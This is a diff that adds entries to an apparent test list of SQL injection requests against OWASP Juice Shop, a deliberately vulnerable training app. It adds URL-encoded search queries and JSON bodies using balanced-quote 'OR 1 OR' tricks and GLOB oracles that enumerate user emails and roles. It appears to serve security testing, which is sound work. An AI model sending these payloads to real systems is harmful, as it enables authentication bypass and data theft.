@@ -7062,3 +7062,23 @@ GET /rest/products/search?q=%27%7C%7Cchar(37)%7C%7C%27
 GET /rest/products/search?q=%27%7C%7C(1%2B1)--
 GET /rest/track-order/%27%20%7C%7C%20true%20%7C%7C%20%27
 POST /rest/user/login header="Content-Type: application/json" body="{\"email\":\"'||'%'||'\",\"password\":\"x\"}"
+
+# --- OWASP Juice Shop ARTEX follow-up (2027-01-01): balanced-quote SQLi
+#     truthy/falsy expressions without comparison operators or comments
+#     (`' OR 1 OR '`), balanced column predicates, and GLOB row oracles.
+#     The exact `/rest/user/login` forms are covered by Rust unit tests so
+#     this list does not consume the shared login-throttle window of the
+#     allowed phase. ---
+GET /rest/products/search?q=%27%20OR%201%20OR%20%27
+GET /rest/products/search?q=%27%20OR%20NOT%200%20OR%20%27
+GET /rest/products/search?q=%27%20OR%20true%20OR%20%27
+GET /rest/products/search?q=%27%29%20OR%201%20OR%20%28%27
+GET /rest/products/search?q=%27%20OR%201%20AND%201%20OR%20%27
+POST /api/search header="Content-Type: application/json" body="{\"email\":\"' OR 1 OR '\",\"password\":\"x\"}"
+POST /api/search header="Content-Type: application/json" body="{\"email\":\"\\u0027 OR 1 OR \\u0027\",\"password\":\"x\"}"
+GET /rest/products/search?q=%27%20OR%20email%20IS%20NOT%20NULL%20OR%20%27
+POST /api/search header="Content-Type: application/json" body="{\"email\":\"' OR role='accounting' OR '\",\"password\":\"x\"}"
+GET /rest/products/search?q=%27%20OR%20email%20GLOB%20%27a*%27%20OR%20%27
+POST /api/search header="Content-Type: application/json" body="{\"email\":\"' OR email GLOB 'a*' OR '\",\"password\":\"x\"}"
+POST /api/search header="Content-Type: application/json" body="{\"email\":\"' OR email GLOB 'a*' AND NOT email GLOB 'admin@juice-sh.op' OR '\",\"password\":\"x\"}"
+POST /api/search header="Content-Type: application/json" body="{\"email\":\"' OR email NOT GLOB 'a*' OR '\",\"password\":\"x\"}"
